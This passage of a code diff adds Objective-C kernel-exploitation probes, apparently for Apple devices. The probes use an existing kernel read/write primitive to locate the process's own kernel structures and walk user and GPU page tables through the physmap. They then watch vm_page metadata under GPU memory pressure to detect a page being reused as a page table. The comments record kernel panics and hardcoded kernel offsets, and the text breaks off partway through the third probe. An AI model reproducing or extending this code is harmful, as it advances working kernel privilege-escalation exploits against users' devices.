+// VMPAGE_RETYPE26: PT_LANDED detector v2 — aperture-guarded.
+//
+//   RETYPE24 panicked ("Unexpected fault in kernel physical aperture",
+//   far=0xfffffdf2bc528400 == PA 0x102ca5b0400 read through delta). APERTURE_
+//   BOUNDS25 (same boot) read the classifier globals cleanly:
+//     0x7e817a0 -> 0xfffffdf000000000   (physmap window floor)
+//     0x7e80e10 -> 0xfffffe0066e04000   (physmap window ceil)
+//   and empirically, across 6 boots: every successful alias read had
+//   PA <= 0x1023cf08000 (1032.95GiB); both panics had PA >= 0x102ca5b0000
+//   (1035.16GiB). So the populated-aperture edge is in (1032.95, 1035.16) GiB.
+//   This probe therefore guards EVERY alias read at ALIAS_MAX_PA = 1033GiB,
+//   and if a victim's page-table path leaves the guard it retains the buffer
+//   and retries with fresh allocations (each 32MB dummy pushes a new L2
+//   table) until it finds an in-guard path.
+//
+//   PT_LANDED detection itself no longer needs any alias read of the leaf:
+//   the victim PA comes from the PTE, and the vm_page metadata (qs/wire) is
+//   read through pagesPtr, a plain kernel VA. qs=14 (vmp_iopl_wired) leaving
+//   14 under pressure == retype candidate.
+//
+//   Launch with env VMPAGE_RETYPE26=1 [ALIAS_MAX_PA=<hex>].
+// ============================================================================
+static void VmpageRetype26Entry(void)
+{
+    int argc = *_NSGetArgc(); char **argv = *_NSGetArgv();
+    BOOL hit = NO;
+    for (int i = 1; i < argc; ++i)
+        if (strcmp(argv[i], "--vmpage-retype26") == 0) hit = YES;
+    if (!hit && getenv("VMPAGE_RETYPE26") != NULL) hit = YES;
+    if (!hit) return;
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"VMPAGE_RETYPE26 begin pid=%d", getpid());
+            UATWriteReport(@"vmpage_retype26.log");
+            EnsureKernelcache();
+            int st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st == KRWStatusSlideStaged)
+                st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st != KRWStatusOK) { PLog(@"krw_init FAIL (%d)", st); exit(1); }
+            uint64_t slide = krw_info().kernelSlide;
+            krw_kread_bulk_session_begin();
+            KRWProcessLayout layout = {0};
+            if (!krw_process_layout(&layout)) { PLog(@"layout fail"); exit(2); }
+            uint64_t head = 0;
+            if (!KReadRawPtr(layout.allproc + slide, &head)) { PLog(@"allproc fail"); exit(3); }
+            int32_t selfPid = getpid();
+            uint64_t proc = head, selfProc = 0;
+            for (int i = 0; proc && i < 4096; ++i) {
+                int32_t pid = -1;
+                if (!RawRead(proc + layout.procPidOffset, &pid, 4)) break;
+                if (pid == selfPid) { selfProc = proc; break; }
+                uint64_t nxt = 0; if (!RawRead(proc, &nxt, 8)) break;
+                proc = Canon47(nxt);
+            }
+            if (!selfProc) { PLog(@"self proc not found"); exit(4); }
+            uint64_t procRO = 0, task = 0, map = 0, pmap = 0;
+            RawRead(selfProc + layout.procROOffset, &procRO, 8); procRO = Canon47(procRO);
+            RawRead(procRO + 0x8, &task, 8); task = Canon47(task);
+            RawRead(task + 0x28, &map, 8); map = Canon47(map);
+            RawRead(map + 0x58, &pmap, 8); pmap = Canon47(pmap);
+            uint64_t rootVA = 0, rootPA = 0;
+            RawRead(pmap, &rootVA, 8);
+            RawRead(pmap + 8, &rootPA, 8);
+            uint64_t delta = rootVA - rootPA;
+            uint32_t firstPnum = 0; uint64_t pagesEnd = 0, pagesPtr = 0;
+            RawRead(0xfffffe0007e80000ULL + slide, &firstPnum, 4);
+            RawRead(0xfffffe0007e80008ULL + slide, &pagesEnd, 8);
+            RawRead(0xfffffe0007e80010ULL + slide, &pagesPtr, 8);
+            uint32_t count = (uint32_t)((pagesEnd - pagesPtr) / 0x40);
+            PLog(@"ROOT rootVA=%#llx rootPA=%#llx delta=%#llx", rootVA, rootPA, delta);
+            PLog(@"VMGLOB firstPnum=%#x count=%u pagesPtr=%#llx",
+                 firstPnum, count, pagesPtr);
+
+            // empirically derived aperture ceiling (see header comment)
+            uint64_t guard = 0x10240000000ULL;   // 1033 GiB
+            const char *genv = getenv("ALIAS_MAX_PA");
+            if (genv) { uint64_t g = 0; if (sscanf(genv, "%llx", (unsigned long long *)&g) == 1 && g) guard = g; }
+            PLog(@"GUARD alias PA ceiling = %#llx (%.3f GiB)", guard, (double)guard / 1073741824.0);
+
+            const uint64_t tm = 0x0000ffffffffc000ULL;
+            id<MTLDevice> dev = MTLCreateSystemDefaultDevice();
+            id<MTLCommandQueue> q = [dev newCommandQueue];
+            NSError *err = nil;
+            NSString *src = @"#include <metal_stdlib>\nusing namespace metal;\n"
+              "kernel void k(device ulong* o[[buffer(0)]], uint g[[thread_position_in_grid]]){ if(g==0) o[0] ^= 0x1; }\n";
+            id<MTLLibrary> lib = [dev newLibraryWithSource:src options:nil error:&err];
+            id<MTLComputePipelineState> pso = lib ? [dev newComputePipelineStateWithFunction:[lib newFunctionWithName:@"k"] error:&err] : nil;
+
+            NSMutableArray *keep = [NSMutableArray array];   // retains all attempts
+            id<MTLBuffer> victim = nil;
+            uint64_t uva = 0, victimPA = 0, l1pa = 0, l2pa = 0;
+            int attempts = 0;
+            for (int a = 0; a < 48 && !victimPA; ++a) {
+                attempts = a + 1;
+                id<MTLBuffer> b = [dev newBufferWithLength:16384 options:MTLResourceStorageModeShared];
+                if (!b) { PLog(@"ATT%d alloc FAIL", a); break; }
+                [keep addObject:b];
+                uint64_t v = (uint64_t)b.contents;
+                uint64_t canary = 0xCAFE26262626BEEFULL;
+                for (int i = 0; i < 2048; ++i) ((uint64_t *)b.contents)[i] = canary;
+                if (pso) {
+                    id<MTLCommandBuffer> cb = [q commandBuffer];
+                    id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+                    [en setComputePipelineState:pso];
+                    [en setBuffer:b offset:0 atIndex:0];
+                    [en dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                    [en endEncoding]; [cb commit]; [cb waitUntilCompleted];
+                }
+                uint64_t ue0=0, ue1=0, ue2=0;
+                if (!RawRead(rootVA + ((v>>36)&0x7ff)*8, &ue0, 8)) { PLog(@"ATT%d l0 read fail", a); continue; }
+                if ((ue0&3)!=3) { PLog(@"ATT%d e0 invalid %#llx", a, ue0); continue; }
+                uint64_t p1 = ue0 & tm;
+                if (p1 >= guard) { PLog(@"ATT%d L1 tbl PA=%#llx out of guard (skip)", a, p1); 
+                                  (void)[dev newBufferWithLength:(32<<20) options:MTLResourceStorageModePrivate]; continue; }
+                if (!RawRead(p1 + delta + ((v>>25)&0x7ff)*8, &ue1, 8)) { PLog(@"ATT%d l1 alias read fail", a); continue; }
+                if ((ue1&3)!=3) { PLog(@"ATT%d e1 invalid %#llx", a, ue1); continue; }
+                uint64_t p2 = ue1 & tm;
+                if (p2 >= guard) { PLog(@"ATT%d L2 tbl PA=%#llx out of guard (skip)", a, p2);
+                                  (void)[dev newBufferWithLength:(32<<20) options:MTLResourceStorageModePrivate]; continue; }
+                if (!RawRead(p2 + delta + ((v>>14)&0x7ff)*8, &ue2, 8)) { PLog(@"ATT%d l2 alias read fail", a); continue; }
+                if ((ue2&3)!=3) { PLog(@"ATT%d e2 invalid %#llx", a, ue2); continue; }
+                uint64_t leaf = ue2 & tm;
+                // leaf content check only when safely inside the guard
+                BOOL leafOk = NO; uint64_t word = 0;
+                if (leaf < guard) {
+                    leafOk = RawRead(leaf + delta, &word, 8);
+                    if (!leafOk || word != canary) {
+                        PLog(@"ATT%d leaf=%#llx leafOk=%d word=%#llx != canary -> skip", a, leaf, leafOk, word);
+                        continue;
+                    }
+                } else {
+                    PLog(@"ATT%d leaf PA=%#llx out of guard (content unverified)", a, leaf);
+                }
+                victim = b; uva = v; victimPA = leaf; l1pa = p1; l2pa = p2;
+                PLog(@"ATT%d PICK userVA=%#llx PA=%#llx L1=%#llx L2=%#llx leafVerified=%d",
+                     a, v, leaf, p1, p2, leafOk);
+            }
+            if (!victim) { PLog(@"no in-guard victim after %d attempts", attempts); exit(6); }
+            PLog(@"VICTIM userVA=%#llx PA=%#llx attempts=%d", uva, victimPA, attempts);
+
+            #define SAMPLE26(tag) do { \
+                uint64_t pn = victimPA >> 14; \
+                if (pn >= firstPnum && pn < (uint64_t)firstPnum + count) { \
+                    uint64_t meta = pagesPtr + (pn - firstPnum) * 0x40ULL; \
+                    uint64_t raw[8]; memset(raw, 0, sizeof raw); \
+                    BOOL ok = RawRead(meta, raw, 64); \
+                    uint8_t qs = (uint8_t)((raw[5] >> 16) & 0xff); \
+                    uint16_t wire = (uint16_t)(raw[5] & 0xffff); \
+                    uint8_t fl = (uint8_t)((raw[5] >> 24) & 0xff); \
+                    PLog(@"SAMPLE %-10s qs=%u wire=%u fl=%#x ok=%d raw2=%016llx raw3=%016llx raw5=%016llx", \
+                         tag, qs & 0xf, wire, fl, ok, raw[2], raw[3], raw[5]); \
+                } else { PLog(@"SAMPLE %-10s pn=%#llx OUT OF vm_pages", tag, pn); } \
+            } while (0)
+
+            SAMPLE26("t0");
+            int64_t lvl = 0; size_t lsz = sizeof lvl;
+            sysctlbyname("kern.memorystatus_level", &lvl, &lsz, NULL, 0);
+            PLog(@"LVL start=%lld", (long long)lvl);
+
+            NSMutableArray *hold = [NSMutableArray array];
+            id<MTLBuffer> src1m = [dev newBufferWithLength:(1<<20) options:MTLResourceStorageModeShared];
+            memset(src1m.contents, 0x5A, 1<<20);
+            int reached = 0, qsChanged = 0, lastQs = -1;
+            for (int r = 0; r < 320; ++r) {
+                id<MTLBuffer> P = [dev newBufferWithLength:(16<<20) options:MTLResourceStorageModePrivate];
+                if (!P) { PLog(@"RAMP alloc FAIL r=%d", r); break; }
+                {
+                    id<MTLCommandBuffer> cb = [q commandBuffer];
+                    id<MTLBlitCommandEncoder> be = [cb blitCommandEncoder];
+                    NSUInteger total = P.length, off = 0, srcLen = src1m.length;
+                    while (off < total) {
+                        NSUInteger chunk = MIN(srcLen, total - off);
+                        [be copyFromBuffer:src1m sourceOffset:0 toBuffer:P destinationOffset:off size:chunk];
+                        off += chunk;
+                    }
+                    [be endEncoding]; [cb commit]; [cb waitUntilCompleted];
+                    if (cb.status != MTLCommandBufferStatusCompleted) { PLog(@"RAMP blit FAIL r=%d", r); break; }
+                }
+                [hold addObject:P];
+                if (r % 2 == 1) {
+                    sysctlbyname("kern.memorystatus_level", &lvl, &lsz, NULL, 0);
+                    uint64_t pn = victimPA >> 14;
+                    if (pn >= firstPnum && pn < (uint64_t)firstPnum + count) {
+                        uint64_t meta = pagesPtr + (pn - firstPnum) * 0x40ULL;
+                        uint64_t raw[8]; memset(raw, 0, sizeof raw);
+                        RawRead(meta, raw, 64);
+                        int qs = (int)((raw[5] >> 16) & 0xff) & 0xf;
+                        if (qs != lastQs) {
+                            PLog(@"RAMP qs CHANGE r=%d lvl=%lld qs=%d wire=%u raw5=%016llx",
+                                 r, (long long)lvl, qs, (unsigned)(raw[5] & 0xffff), raw[5]);
+                            lastQs = qs; qsChanged++;
+                        }
+                    }
+                    if (lvl < 25) { reached = 1; PLog(@"RAMP PRESSURE REACHED r=%d lvl=%lld held=%luMB",
+                                                       r, (long long)lvl, (unsigned long)(r+1)*16); break; }
+                }
+            }
+            PLog(@"RAMP done reached=%d qsChanges=%d held=%luMB", reached, qsChanged, (unsigned long)hold.count*16);
+            SAMPLE26("after-ramp");
+            for (int t = 0; t < 20; ++t) {
+                usleep(200000);
+                SAMPLE26("hold");
+            }
+            [hold removeAllObjects];
+            SAMPLE26("end");
+            PLog(@"VMPAGE_RETYPE26 done");
+            UATWriteReport(@"vmpage_retype26.log");
+            exit(0);
+        }
+    });
+}
+__attribute__((constructor(131)))
+static void VmpageRetype26Ctor(void){ VmpageRetype26Entry(); }
+
+// ============================================================================
+// VMPAGE_RETYPE27: PT_LANDED detector v3 — victim PA via GPU page-table walk.
+//
+//   RETYPE26 showed the user pmap L1 table page sits above the physmap
+//   aperture (PA 0x10278a44000, 9.61GiB — 48 fresh buffers all shared the
+//   same L1 table), so the user-page-table walk is unusable this boot.
+//   But the GPU page tables (TTBAT -> ctx root -> L1 -> L2) were allocated
+//   low in every previous boot (3.4..7.7 GiB), well inside the aperture.
+//   So: snapshot TTBAT ctx valid bits, create Metal device + submit, find the
+//   ctx slot that turned valid (fallback: highest valid), walk GPU tables to
+//   the leaf PA for our 16KB Shared buffer, then sample that page's vm_page
+//   metadata (qs/wire/flags) through pagesPtr (a plain kernel VA, no alias).
+//   Every alias PA is guard-checked against ALIAS_MAX_PA (default 9 GiB).
+//   Launch with env VMPAGE_RETYPE27=1.
+// ============================================================================
+static void VmpageRetype27Entry(void)
+{
+    int argc = *_NSGetArgc(); char **argv = *_NSGetArgv();
+    BOOL hit = NO;
+    for (int i = 1; i < argc; ++i)
+        if (strcmp(argv[i], "--vmpage-retype27") == 0) hit = YES;
+    if (!hit && getenv("VMPAGE_RETYPE27") != NULL) hit = YES;
+    if (!hit) return;
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"VMPAGE_RETYPE27 begin pid=%d", getpid());
+            UATWriteReport(@"vmpage_retype27.log");
+            EnsureKernelcache();
+            int st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st == KRWStatusSlideStaged)
+                st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st != KRWStatusOK) { PLog(@"krw_init FAIL (%d)", st); exit(1); }
+            uint64_t slide = krw_info().kernelSlide;
+            krw_kread_bulk_session_begin();
+            KRWProcessLayout layout = {0};
+            if (!krw_process_layout(&layout)) { PLog(@"layout fail"); exit(2); }
+            uint64_t head = 0;
+            if (!KReadRawPtr(layout.allproc + slide, &head)) { PLog(@"allproc fail"); exit(3); }
+            int32_t selfPid = getpid();
+            uint64_t proc = head, selfProc = 0;
+            for (int i = 0; proc && i < 4096; ++i) {
+                int32_t pid = -1;
+                if (!RawRead(proc + layout.procPidOffset, &pid, 4)) break;
+                if (pid == selfPid) { selfProc = proc; break; }
+                uint64_t nxt = 0; if (!RawRead(proc, &nxt, 8)) break;
+                proc = Canon47(nxt);
+            }
+            if (!selfProc) { PLog(@"self proc not found"); exit(4); }
+            uint64_t procRO = 0, task = 0, map = 0, pmap = 0;
+            RawRead(selfProc + layout.procROOffset, &procRO, 8); procRO = Canon47(procRO);
+            RawRead(procRO + 0x8, &task, 8); task = Canon47(task);
+            RawRead(task + 0x28, &map, 8); map = Canon47(map);
+            RawRead(map + 0x58, &pmap, 8); pmap = Canon47(pmap);
+
+            uint32_t firstPnum = 0; uint64_t pagesEnd = 0, pagesPtr = 0;
+            RawRead(0xfffffe0007e80000ULL + slide, &firstPnum, 4);
+            RawRead(0xfffffe0007e80008ULL + slide, &pagesEnd, 8);
+            RawRead(0xfffffe0007e80010ULL + slide, &pagesPtr, 8);
+            uint32_t count = (uint32_t)((pagesEnd - pagesPtr) / 0x40);
+            PLog(@"VMGLOB firstPnum=%#x count=%u pagesPtr=%#llx",
+                 firstPnum, count, pagesPtr);
+
+            // pmap root VA and its pa-derived delta are NOT needed: GPU walk
+            // only. But read pmap+0/8 just to log (kernel VA read, safe).
+            uint64_t rootVA = 0, rootPA = 0;
+            RawRead(pmap, &rootVA, 8);
+            RawRead(pmap + 8, &rootPA, 8);
+            uint64_t delta = rootVA - rootPA;
+            PLog(@"ROOT rootVA=%#llx rootPA=%#llx delta=%#llx", rootVA, rootPA, delta);
+
+            uint64_t guard = 0x10240000000ULL;   // 9 GiB above DRAM base
+            const char *genv = getenv("ALIAS_MAX_PA");
+            if (genv) { uint64_t g = 0; if (sscanf(genv, "%llx", (unsigned long long *)&g) == 1 && g) guard = g; }
+
+            // snapshot TTBAT ctx valid bits BEFORE creating our device
+            uint64_t TTBAT = 0;
+            RawRead(0xfffffe000b80ec48ULL + slide, &TTBAT, 8);
+            uint64_t w0[128]; memset(w0, 0, sizeof w0);
+            for (int i = 0; i < 128; ++i) RawRead(TTBAT + (uint64_t)i * 8, &w0[i], 8);
+            int prevValid = 0;
+            for (int c = 0; c < 64; ++c) if (w0[c*2] & 1) prevValid++;
+            PLog(@"TTBAT=%#llx preValid=%d", TTBAT, prevValid);
+
+            id<MTLDevice> dev = MTLCreateSystemDefaultDevice();
+            id<MTLCommandQueue> q = [dev newCommandQueue];
+            id<MTLBuffer> buf = [dev newBufferWithLength:16384 options:MTLResourceStorageModeShared];
+            uint64_t uva = (uint64_t)buf.contents;
+            uint64_t gva = (uint64_t)buf.gpuAddress;
+            uint64_t canary = 0xCAFE27272727BEEFULL;
+            for (int i = 0; i < 2048; ++i) ((uint64_t *)buf.contents)[i] = canary;
+            NSError *err = nil;
+            NSString *src = @"#include <metal_stdlib>\nusing namespace metal;\n"
+              "kernel void k(device ulong* o[[buffer(0)]], uint g[[thread_position_in_grid]]){ if(g==0) o[0] ^= 0x1; }\n";
+            id<MTLLibrary> lib = [dev newLibraryWithSource:src options:nil error:&err];
+            id<MTLComputePipelineState> pso = lib ? [dev newComputePipelineStateWithFunction:[lib newFunctionWithName:@"k"] error:&err] : nil;
+            if (pso) {
+                id<MTLCommandBuffer> cb = [q commandBuffer];
+                id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+                [en setComputePipelineState:pso];
+                [en setBuffer:buf offset:0 atIndex:0];
+                [en dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                [en endEncoding]; [cb commit]; [cb waitUntilCompleted];
+            }
+            PLog(@"BUF userVA=%#llx gpuVA=%#llx canary=%#llx", uva, gva, ((uint64_t*)buf.contents)[0]);
+
+            // snapshot TTBAT again, find newly valid slot (else highest valid)
+            uint64_t w[128]; memset(w, 0, sizeof w);
+            for (int i = 0; i < 128; ++i) RawRead(TTBAT + (uint64_t)i * 8, &w[i], 8);
+            int slot = -1;
+            for (int c = 0; c < 64; ++c) {
+                if ((w[c*2] & 1) && !(w0[c*2] & 1)) { slot = c; break; }
+            }
+            if (slot < 0) { for (int c = 0; c < 64; ++c) if (w[c*2] & 1) slot = c; }
+            if (slot < 0) { PLog(@"no valid ctx slot"); exit(5); }
+            uint64_t d0 = w[slot*2];
+            uint64_t gpuRootPA = d0 & 0x3FFFFFFC000ULL;
+            PLog(@"CTX slot=%d d0=%016llx gpuRootPA=%#llx", slot, d0, gpuRootPA);
+
+            const uint64_t tm = 0x0000ffffffffc000ULL;
+            uint64_t gl0 = (gva >> 36) & 0x7ff, gl1 = (gva >> 25) & 0x7ff, gl2 = (gva >> 14) & 0x7ff;
+            PLog(@"GPU walk idx l0=%llu l1=%llu l2=%llu", gl0, gl1, gl2);
+
+            // guarded alias read helper macro (abort walk if any table is out)
+            #define GUARDED_READ(pa, out, sz, tag) \
+                (((pa) && ((pa) & 0x3fff) == 0 && (pa) < guard) \
+                    ? RawRead((pa) + delta, (out), (sz)) \
+                    : (PLog(@"WALK %s: PA=%#llx not guarded (guard=%#llx)", tag, (uint64_t)(pa), guard), NO))
+
+            uint64_t leafPA = 0;
+            uint64_t e0 = 0, e1 = 0, e2 = 0, l1pa = 0, l2pa = 0;
+            uint64_t groot[2048]; memset(groot, 0, sizeof groot);
+            if (!GUARDED_READ(gpuRootPA, groot, 0x4000, "root")) { PLog(@"root read skipped"); exit(7); }
+            e0 = groot[gl0];
+            PLog(@"L0 e0=%016llx", e0);
+            if ((e0 & 3) == 3) {
+                l1pa = e0 & tm;
+                uint64_t l1t[2048]; memset(l1t, 0, sizeof l1t);
+                if (!GUARDED_READ(l1pa, l1t, 0x4000, "l1")) { PLog(@"l1 skipped"); exit(8); }
+                e1 = l1t[gl1];
+                PLog(@"L1 e1=%016llx", e1);
+                if ((e1 & 3) == 3) {
+                    l2pa = e1 & tm;
+                    uint64_t l2t[2048]; memset(l2t, 0, sizeof l2t);
+                    if (!GUARDED_READ(l2pa, l2t, 0x4000, "l2")) { PLog(@"l2 skipped"); exit(9); }
+                    e2 = l2t[gl2];
+                    PLog(@"L2 e2=%016llx", e2);
+                    if ((e2 & 3) == 3) leafPA = e2 & tm;
+                }
+            }
+            if (!leafPA) { PLog(@"GPU walk failed to find leaf"); exit(10); }
+            PLog(@"VICTIM userVA=%#llx PA=%#llx (root=%#llx l1=%#llx l2=%#llx)",
+                 uva, leafPA, gpuRootPA, l1pa, l2pa);
+
+            // one guarded leaf content check (canary) to prove identity
+            {
+                uint64_t word = 0;
+                if (leafPA < guard) {
+                    BOOL ok = RawRead(leafPA + delta, &word, 8);
+                    PLog(@"LEAFCHECK ok=%d word=%#llx match=%d", ok, word,
+                         (word == ((uint64_t*)buf.contents)[0]) ? 1 : 0);
+                } else {
+                    PLog(@"LEAFCHECK skipped: leafPA=%#llx above guard", leafPA);
+                }
+            }
+
+            #define SAMPLE27(tag) do { \
+                uint64_t pn = leafPA >> 14; \
+                if (pn >= firstPnum && pn < (uint64_t)firstPnum + count) { \
+                    uint64_t meta = pagesPtr + (pn - firstPnum) * 0x40ULL; \
+                    uint64_t raw[8]; memset(raw, 0, sizeof raw); \
+                    BOOL ok = RawRead(meta, raw, 64); \
+                    uint8_t qs = (uint8_t)((raw[5] >> 16) & 0xff); \
+                    uint16_t wire = (uint16_t)(raw[5] & 0xffff); \
+                    uint8_t fl = (uint8_t)((raw[5] >> 24) & 0xff); \
+                    PLog(@"SAMPLE %-10s qs=%u wire=%u fl=%#x ok=%d raw2=%016llx raw3=%016llx raw5=%016llx", \
+                         tag, qs & 0xf, wire, fl, ok, raw[2], raw[3], raw[5]); \
+                } else { PLog(@"SAMPLE %-10s pn=%#llx OUT OF vm_pages", tag, (leafPA>>14)); } \
+            } while (0)
+
+            SAMPLE27("t0");
+            int64_t lvl = 0; size_t lsz = sizeof lvl;
+            sysctlbyname("kern.memorystatus_level", &lvl, &lsz, NULL, 0);
+            PLog(@"LVL start=%lld", (long long)lvl);
+
+            NSMutableArray *hold = [NSMutableArray array];
+            id<MTLBuffer> src1m = [dev newBufferWithLength:(1<<20) options:MTLResourceStorageModeShared];
+            memset(src1m.contents, 0x5A, 1<<20);
+            int reached = 0, qsChanges = 0, lastQs = -1;
+            for (int r = 0; r < 320; ++r) {
+                id<MTLBuffer> P = [dev newBufferWithLength:(16<<20) options:MTLResourceStorageModePrivate];
+                if (!P) { PLog(@"RAMP alloc FAIL r=%d", r); break; }
+                {
+                    id<MTLCommandBuffer> cb = [q commandBuffer];
+                    id<MTLBlitCommandEncoder> be = [cb blitCommandEncoder];
+                    NSUInteger total = P.length, off = 0, srcLen = src1m.length;
+                    while (off < total) {
+                        NSUInteger chunk = MIN(srcLen, total - off);
+                        [be copyFromBuffer:src1m sourceOffset:0 toBuffer:P destinationOffset:off size:chunk];
+                        off += chunk;
+                    }
+                    [be endEncoding]; [cb commit]; [cb waitUntilCompleted];
+                    if (cb.status != MTLCommandBufferStatusCompleted) { PLog(@"RAMP blit FAIL r=%d", r); break; }
+                }
+                [hold addObject:P];
+                if (r % 2 == 1) {
+                    sysctlbyname("kern.memorystatus_level", &lvl, &lsz, NULL, 0);
+                    uint64_t pn = leafPA >> 14;
+                    if (pn >= firstPnum && pn < (uint64_t)firstPnum + count) {
+                        uint64_t meta = pagesPtr + (pn - firstPnum) * 0x40ULL;
+                        uint64_t raw[8]; memset(raw, 0, sizeof raw);
+                        RawRead(meta, raw, 64);
+                        int qs = (int)((raw[5] >> 16) & 0xff) & 0xf;
+                        if (qs != lastQs) {
+                            PLog(@"RAMP qs CHANGE r=%d lvl=%lld qs=%d wire=%u raw5=%016llx",
+                                 r, (long long)lvl, qs, (unsigned)(raw[5] & 0xffff), raw[5]);
+                            lastQs = qs; qsChanges++;
+                        }
+                    }
+                    if (lvl < 25) { reached = 1; PLog(@"RAMP PRESSURE REACHED r=%d lvl=%lld held=%luMB",
+                                                       r, (long long)lvl, (unsigned long)(r+1)*16); break; }
+                }
+            }
+            PLog(@"RAMP done reached=%d qsChanges=%d held=%luMB", reached, qsChanges, (unsigned long)hold.count*16);
+            SAMPLE27("after-ramp");
+            for (int t = 0; t < 20; ++t) {
+                usleep(200000);
+                SAMPLE27("hold");
+            }
+            [hold removeAllObjects];
+            SAMPLE27("end");
+            PLog(@"VMPAGE_RETYPE27 done");
+            UATWriteReport(@"vmpage_retype27.log");
+            exit(0);
+        }
+    });
+}
+__attribute__((constructor(132)))
+static void VmpageRetype27Ctor(void){ VmpageRetype27Entry(); }
+
+// ============================================================================
+// VMPAGE_RETYPE28: PT_LANDED detector v4 — page CONTENT classification.
+//
+//   RETYPE27 proved the GPU-page-table route works and that vm_page qs/wire
+//   alone stay flat under 4.4GB pressure (qs=10 wire=0 throughout). This probe
+//   adds the actual 16e Run-193 judgement: read the victim page's CONTENT and
+//   classify it.
+//
+//   Safety: once a PA has been read successfully through the physmap alias in
+//   this boot, re-reading that SAME PA is safe (aperture coverage per-PA is a
+//   boot-time property). So we validate the leaf once, then re-read freely.
+//
+//   Two victims (both 16KB, GPU-touched) to double the observable surface and
+//   to compare qs between storage modes:
+//     V0 = MTLResourceStorageModeShared
+//     V1 = MTLResourceStorageModePrivate
+//
+//   Classification of the first 64B:
+//     MAGIC  : qword0 == canary
+//     ZERO   : all 64B zero
+//     PTE    : >=2 qwords with (v&3)==3 and (v&tm) inside vm_pages range
+//     OTHER  : anything else (logged raw)
+//
+//   Launch with env VMPAGE_RETYPE28=1.
+// ============================================================================
+static void VmpageRetype28Entry(void)
+{
+    int argc = *_NSGetArgc(); char **argv = *_NSGetArgv();
+    BOOL hit = NO;
+    for (int i = 1; i < argc; ++i)
+        if (strcmp(argv[i], "--vmpage-retype28") == 0) hit = YES;
+    if (!hit && getenv("VMPAGE_RETYPE28") != NULL) hit = YES;
+    if (!hit) return;
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            PLog(@"VMPAGE_RETYPE28 begin pid=%d", getpid());
+            UATWriteReport(@"vmpage_retype28.log");
+            EnsureKernelcache();
+            int st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st == KRWStatusSlideStaged)
+                st = krw_init(^(NSString *line) { PLog(@"krw: %@", line); });
+            if (st != KRWStatusOK) { PLog(@"krw_init FAIL (%d)", st); exit(1); }
+            uint64_t slide = krw_info().kernelSlide;
+            krw_kread_bulk_session_begin();
+            KRWProcessLayout layout = {0};
+            if (!krw_process_layout(&layout)) { PLog(@"layout fail"); exit(2); }
+            uint64_t head = 0;
+            if (!KReadRawPtr(layout.allproc + slide, &head)) { PLog(@"allproc fail"); exit(3); }
+            int32_t selfPid = getpid();
+            uint64_t proc = head, selfProc = 0;
+            for (int i = 0; proc && i < 4096; ++i) {
+                int32_t pid = -1;
+                if (!RawRead(proc + layout.procPidOffset, &pid, 4)) break;
+                if (pid == selfPid) { selfProc = proc; break; }
+                uint64_t nxt = 0; if (!RawRead(proc, &nxt, 8)) break;
+                proc = Canon47(nxt);
+            }
+            if (!selfProc) { PLog(@"self proc not found"); exit(4); }
+            uint64_t procRO = 0, task = 0, map = 0, pmap = 0;
+            RawRead(selfProc + layout.procROOffset, &procRO, 8); procRO = Canon47(procRO);
+            RawRead(procRO + 0x8, &task, 8); task = Canon47(task);
+            RawRead(task + 0x28, &map, 8); map = Canon47(map);
+            RawRead(map + 0x58, &pmap, 8); pmap = Canon47(pmap);
+            uint64_t rootVA = 0, rootPA = 0;
+            RawRead(pmap, &rootVA, 8);
+            RawRead(pmap + 8, &rootPA, 8);
+            uint64_t delta = rootVA - rootPA;
+
+            uint32_t firstPnum = 0; uint64_t pagesEnd = 0, pagesPtr = 0;
+            RawRead(0xfffffe0007e80000ULL + slide, &firstPnum, 4);
+            RawRead(0xfffffe0007e80008ULL + slide, &pagesEnd, 8);
+            RawRead(0xfffffe0007e80010ULL + slide, &pagesPtr, 8);
+            uint32_t count = (uint32_t)((pagesEnd - pagesPtr) / 0x40);
+            uint64_t vmLo = (uint64_t)firstPnum << 14;
+            uint64_t vmHi = (uint64_t)(firstPnum + count) << 14;
+            PLog(@"ROOT delta=%#llx VMGLOB firstPnum=%#x count=%u range=[%#llx,%#llx)",
+                 delta, firstPnum, count, vmLo, vmHi);
+
+            uint64_t guard = 0x10240000000ULL;   // +9GiB, see APERTURE_BOUNDS25
+            const char *genv = getenv("ALIAS_MAX_PA");
+            if (genv) { uint64_t g = 0; if (sscanf(genv, "%llx", (unsigned long long *)&g)==1 && g) guard = g; }
+
+            uint64_t TTBAT = 0;
+            RawRead(0xfffffe000b80ec48ULL + slide, &TTBAT, 8);
+            uint64_t w0[128]; memset(w0, 0, sizeof w0);
+            for (int i = 0; i < 128; ++i) RawRead(TTBAT + (uint64_t)i * 8, &w0[i], 8);
+
+            id<MTLDevice> dev = MTLCreateSystemDefaultDevice();
+            id<MTLCommandQueue> q = [dev newCommandQueue];
+            NSError *err = nil;
+            NSString *src = @"#include <metal_stdlib>\nusing namespace metal;\n"
+              "kernel void k(device ulong* o[[buffer(0)]], uint g[[thread_position_in_grid]]){ if(g==0) o[0] ^= 0x1; }\n";
+            id<MTLLibrary> lib = [dev newLibraryWithSource:src options:nil error:&err];
+            id<MTLComputePipelineState> pso = lib ? [dev newComputePipelineStateWithFunction:[lib newFunctionWithName:@"k"] error:&err] : nil;
+
+            // two victims
+            id<MTLBuffer> vs[2] = {nil, nil};
+            uint64_t vpa[2] = {0, 0}, vgva[2] = {0, 0}, vuva[2] = {0, 0};
+            uint64_t vcan[2] = {0xCAFE28282828BEEFULL, 0xCAFE28282828C0DEULL};
+            const char *vname[2] = {"V0-shared", "V1-private"};
+            vs[0] = [dev newBufferWithLength:16384 options:MTLResourceStorageModeShared];
